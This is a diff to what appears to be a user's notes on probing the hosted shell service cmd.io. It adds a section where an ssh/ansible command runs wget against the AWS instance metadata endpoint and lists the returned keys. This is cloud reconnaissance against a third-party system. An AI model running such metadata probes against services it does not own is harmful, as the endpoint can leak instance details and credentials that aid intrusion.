@@ -66,4 +66,32 @@ lo        Link encap:Local Loopback
 
 I tried the envy before , cmd.io seems a hosted version of envy , using sshcommand redirect to docker entry point , is that right ? Using network command like nc/netstat won't be much useful as I expect the command running currently context/machine not remote . 
 
+### Wow it hosted in aws 
+
+```
+ssh alpha.cmd.io ansible all -c local -i 'localhost,' -m raw -a \'wget -qO- http://169.254.169.254/latest/meta-data/\'      
+localhost | SUCCESS | rc=0 >>
+ami-id
+ami-launch-index
+ami-manifest-path
+block-device-mapping/
+hostname
+instance-action
+instance-id
+instance-type
+local-hostname
+local-ipv4
+mac
+metrics/
+network/
+placement/
+profile
+public-hostname
+public-ipv4
+public-keys/
+reservation-id
+security-groups
+services/
+
+```
 ### More to be Added
